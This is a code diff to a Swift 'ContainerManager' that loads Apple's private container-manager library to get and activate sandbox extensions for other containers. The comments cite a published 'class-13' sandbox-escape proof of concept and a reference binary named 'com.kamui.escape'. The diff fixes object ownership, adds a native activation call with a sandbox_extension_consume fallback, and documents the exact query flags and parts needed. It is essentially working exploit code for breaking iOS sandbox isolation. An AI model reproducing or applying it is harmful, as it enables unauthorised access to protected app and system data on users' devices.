@@ -18,35 +18,49 @@ import Foundation
 ///     container_query_set_group_identifiers(query, xpc_string)
 ///     container_query_operation_set_flags(query, 0x8100000000)
 ///     container_query_operation_set_part(query, 0)
-///     container_query_get_single_result(query)   -> object
+///     container_query_get_single_result(query)   -> borrowed
+///     container_object_copy(borrowed)            -> object   (owned)
 ///     container_object_get_path(object)          -> path
-///     container_copy_sandbox_token(object)       -> char*  (malloc'd)
-///     sandbox_extension_consume(token)           -> handle
-///     free(token)
+///     container_copy_sandbox_token(object)       -> char*    (malloc'd)
+///     container_object_sandbox_extension_activate(object, false)
+///     ... work ...
+///     container_object_free(object)              -> revokes the extension
 ///
-/// ## What the earlier versions got wrong
+/// ## Why the copy, and why the activate call
 ///
-/// Every constant and every ownership rule below is measured against the
-/// reference binary (`FixFMI`, `com.kamui.escape`) and the published class-13
-/// PoC (`0xjohnnydev/MobileHouseArrest-PoC`):
+/// The published class-13 PoC (`0xjohnnydev/MobileHouseArrest-PoC`, `poc.m`,
+/// `run_mobilegestalt_class13_poc`) is the reference for this request, and it
+/// does three things this file used to get wrong:
 ///
-///   1. `container_query_set_group_identifiers` takes a **single xpc string**,
-///      not an array.  The name says "identifiers" plural but the argument is
-///      one object; an array matches nothing.
-///   2. The flags for class 13 are `0x8100000000`.  `0x900000000` is the
-///      class-2 app-data mask, and a wrong mask resolves no result at all -
-///      which reads exactly like "no such container".
-///   3. The part is `0` for the whole container and `3` for `Library/Caches`.
-///      The state file is at `Library/Preferences`, inside the whole container.
-///   4. `container_copy_sandbox_token` returns a **malloc'd C string**, not an
-///      xpc object.  Releasing it with `xpc_release` corrupts the heap, which is
-///      why an earlier build saw the token come back nil.
-///   5. The extension is activated by feeding that string to
-///      `sandbox_extension_consume`.  The reference does not link
-///      `container_object_copy`, `container_object_free` or
-///      `container_object_sandbox_extension_activate` at all, so neither does
-///      this: the object is borrowed from the query and the extension lives for
-///      the life of the process.
+///   1. `container_query_get_single_result` returns a **borrowed** object that
+///      dies with the query.  The PoC copies it with `container_object_copy`
+///      before touching it, and every later call - path, token, activate, free -
+///      goes through the copy.
+///   2. The extension is activated with
+///      `container_object_sandbox_extension_activate(object, false)`, not by
+///      feeding the token to `sandbox_extension_consume`.  The PoC frees the
+///      token immediately after checking it is non-empty and never consumes it.
+///   3. `container_object_free` is what revokes the extension, so it is called
+///      after the work is done - not before, and not never.
+///
+/// `sandbox_extension_consume` is kept as a second route: it is the generic
+/// libsystem_sandbox entry point and some builds answer it when the MCM-native
+/// call does not.  It is only tried when the native call fails, and the log says
+/// which one worked.
+///
+/// ## The constants
+///
+///   * `container_query_set_group_identifiers` takes a **single xpc string**,
+///     not an array.  The name says "identifiers" plural but the argument is one
+///     object; an array matches nothing.
+///   * The flags for class 13 are `0x8100000000`.  `0x900000000` is the class-2
+///     app-data mask, and a wrong mask resolves no result at all - which reads
+///     exactly like "no such container".
+///   * The part is `0` for the whole container and `3` for `Library/Caches`.
+///     The state file is at `Library/Preferences`, inside the whole container.
+///   * `container_copy_sandbox_token` returns a **malloc'd C string**, not an
+///     xpc object.  Releasing it with `xpc_release` corrupts the heap, which is
+///     why an earlier build saw the token come back nil.
 struct ContainerManager {
 
     // MARK: - Types
@@ -62,7 +76,10 @@ struct ContainerManager {
     private typealias QueryGetLastError = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
     private typealias ErrorGetMessage = @convention(c) (UnsafeMutableRawPointer?) -> UnsafePointer<CChar>?
     private typealias ErrorGetPosix = @convention(c) (UnsafeMutableRawPointer?) -> Int32
+    private typealias ObjectCopy = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
+    private typealias ObjectFree = @convention(c) (UnsafeMutableRawPointer?) -> Void
     private typealias ObjectGetPath = @convention(c) (UnsafeMutableRawPointer?) -> UnsafePointer<CChar>?
+    private typealias ObjectActivate = @convention(c) (UnsafeMutableRawPointer?, Bool) -> Bool
     private typealias CopySandboxToken = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutablePointer<CChar>?
     private typealias SandboxConsume = @convention(c) (UnsafePointer<CChar>) -> Int64
     private typealias XPCStringCreate = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
@@ -81,7 +98,10 @@ struct ContainerManager {
     private let queryGetLastError: QueryGetLastError?
     private let errorGetMessage: ErrorGetMessage?
     private let errorGetPosix: ErrorGetPosix?
+    private let objectCopy: ObjectCopy
+    private let objectFree: ObjectFree
     private let objectGetPath: ObjectGetPath
+    private let objectActivate: ObjectActivate?
     private let copySandboxToken: CopySandboxToken
     private let sandboxConsume: SandboxConsume
     private let xpcStringCreate: XPCStringCreate
@@ -92,7 +112,9 @@ struct ContainerManager {
     /// Load the library and resolve every entry point.
     ///
     /// The error accessors are optional: they exist to explain a refusal, and a
-    /// build that lacks them should still be able to try the query.
+    /// build that lacks them should still be able to try the query.  The
+    /// activate call is optional for the same reason - the consume route is
+    /// tried when it is missing.
     init() throws {
         let path = "/usr/lib/system/libsystem_containermanager.dylib"
         guard let handle = dlopen(path, RTLD_NOW) else {
@@ -120,12 +142,15 @@ struct ContainerManager {
         querySetPart = try symbol("container_query_operation_set_part", as: QuerySetPart.self)
         queryGetSingleResult = try symbol("container_query_get_single_result", as: QueryGetSingleResult.self)
         queryFree = try symbol("container_query_free", as: QueryFree.self)
+        objectCopy = try symbol("container_object_copy", as: ObjectCopy.self)
+        objectFree = try symbol("container_object_free", as: ObjectFree.self)
         objectGetPath = try symbol("container_object_get_path", as: ObjectGetPath.self)
         copySandboxToken = try symbol("container_copy_sandbox_token", as: CopySandboxToken.self)
         sandboxConsume = try symbol("sandbox_extension_consume", as: SandboxConsume.self)
         xpcStringCreate = try symbol("xpc_string_create", as: XPCStringCreate.self)
         xpcRelease = try symbol("xpc_release", as: XPCRelease.self)
 
+        objectActivate = optionalSymbol("container_object_sandbox_extension_activate", as: ObjectActivate.self)
         queryGetLastError = optionalSymbol("container_query_get_last_error", as: QueryGetLastError.self)
         errorGetMessage = optionalSymbol("container_error_get_message", as: ErrorGetMessage.self)
         errorGetPosix = optionalSymbol("container_error_get_posix_errno", as: ErrorGetPosix.self)
@@ -135,9 +160,9 @@ struct ContainerManager {
 
     /// One container, by class and identifier.
     ///
-    /// The returned `Resolved` carries the object handle for diagnostics only:
-    /// the extension is not revoked by freeing it, because the reference does
-    /// not free it either and the extension outlives the call.
+    /// The returned `Resolved` carries the **owned** object, because the
+    /// extension belongs to it: freeing the object is what revokes the
+    /// extension, so the caller holds it until the work is done.
     func resolve(identifier: String, containerClass: ContainerAccess.ContainerClass) throws -> ContainerAccess.Resolved {
         guard let query = queryCreate() else {
             throw ContainerAccess.AccessError.queryFailed("container_query_create returned nil")
@@ -165,44 +190,97 @@ struct ContainerManager {
         querySetFlags(query, containerClass.flags)
         querySetPart(query, containerClass.part)
 
-        guard let object = queryGetSingleResult(query) else {
+        guard let borrowed = queryGetSingleResult(query) else {
             throw ContainerAccess.AccessError.noContainer(identifier + describeLastError(query))
         }
 
+        // The result is borrowed: it dies with the query.  Everything below goes
+        // through the copy, which is also what owns the extension.
+        guard let object = objectCopy(borrowed) else {
+            throw ContainerAccess.AccessError.noContainer(identifier + " (the result could not be copied)")
+        }
+
         guard let pathPointer = objectGetPath(object) else {
+            objectFree(object)
             throw ContainerAccess.AccessError.noContainer(identifier + " (no path on the result)")
         }
-        let path = String(cString: pathPointer)
+        let path = Self.normalize(String(cString: pathPointer))
 
-        // The token is a malloc'd C string, not an xpc object.  It is handed to
-        // sandbox_extension_consume and then freed with `free` - releasing a C
-        // string with `xpc_release` corrupts the heap, which is why an earlier
-        // build saw nil here.
+        // The token is a malloc'd C string, not an xpc object.  It is checked
+        // for content and freed with `free` - releasing a C string with
+        // `xpc_release` corrupts the heap, which is why an earlier build saw nil
+        // here.
         guard let token = copySandboxToken(object) else {
+            objectFree(object)
             throw ContainerAccess.AccessError.tokenFailed("container_copy_sandbox_token returned nil")
         }
-        let handle = sandboxConsume(UnsafePointer(token))
+        let tokenIsEmpty = token.pointee == 0
+        var activated = false
+        var route = ""
+        var detail = ""
+
+        if tokenIsEmpty {
+            detail = "the sandbox token was empty"
+        } else {
+            // The MCM-native activation, which is the route the published
+            // class-13 PoC uses and the one `container_object_free` revokes.
+            if let objectActivate {
+                activated = objectActivate(object, false)
+                route = "activate"
+                if !activated {
+                    detail = "container_object_sandbox_extension_activate returned false"
+                }
+            }
+            // The generic libsystem_sandbox call, as a second route.
+            if !activated {
+                let handle = sandboxConsume(UnsafePointer(token))
+                activated = handle > 0
+                route = "consume"
+                if !activated {
+                    let line = "sandbox_extension_consume returned \(handle)"
+                    detail = detail.isEmpty ? line : detail + "; " + line
+                }
+            }
+        }
         free(token)
 
-        guard handle > 0 else {
-            throw ContainerAccess.AccessError.tokenFailed("sandbox_extension_consume returned \(handle)")
+        guard activated else {
+            objectFree(object)
+            throw ContainerAccess.AccessError.tokenFailed(detail)
         }
 
         return ContainerAccess.Resolved(path: path,
                                         containerClass: containerClass,
                                         extended: true,
+                                        route: route,
                                         handle: object)
     }
 
     // MARK: - Release
 
-    /// Nothing to release.
+    /// Free the owned object, which revokes the extension.
     ///
-    /// The container object is owned by the query and freed with it, and the
-    /// sandbox extension stays valid for the life of the process.  The reference
-    /// does the same: it never frees the object, and its extension outlives the
-    /// call.
-    func release(_ resolved: ContainerAccess.Resolved) {}
+    /// Called once the work is done.  A container that is never released keeps
+    /// its extension for the life of the process, which is harmless but untidy -
+    /// and it leaks the object.
+    func release(_ resolved: ContainerAccess.Resolved) {
+        guard let handle = resolved.handle else { return }
+        objectFree(handle)
+    }
+
+    // MARK: - Helpers
+
+    /// `/var/...` -> `/private/var/...`.
+    ///
+    /// The container manager answers with whichever form it holds internally,
+    /// and the published PoC normalises before comparing.  On iOS `/var` is a
+    /// symlink to `/private/var`, so both resolve, but a stable form makes the
+    /// log readable and the path comparisons honest.
+    static func normalize(_ path: String) -> String {
+        if path == "/var" { return "/private/var" }
+        if path.hasPrefix("/var/") { return "/private" + path }
+        return path
+    }
 
     // MARK: - Diagnostics
 
